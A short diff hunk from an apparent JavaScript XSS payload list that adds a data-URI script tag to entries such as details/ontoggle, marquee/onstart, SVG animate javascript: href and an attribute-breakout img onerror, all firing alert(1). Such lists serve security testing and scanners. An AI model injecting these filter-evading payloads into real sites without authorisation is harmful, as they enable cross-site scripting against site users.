@@ -8,6 +8,7 @@ const payloads = {
     '<details open ontoggle=alert(1)>',
     '<marquee onstart=alert(1)>',
     '<svg><a><animate attributeName=href values=javascript:alert(1) /><text x=20 y=20>Click</text></a></svg>',
+    '<script src="data:text/javascript,alert(1)"></script>',
   ],
   attribute: [
     '"><img src=x onerror=alert(1)>',
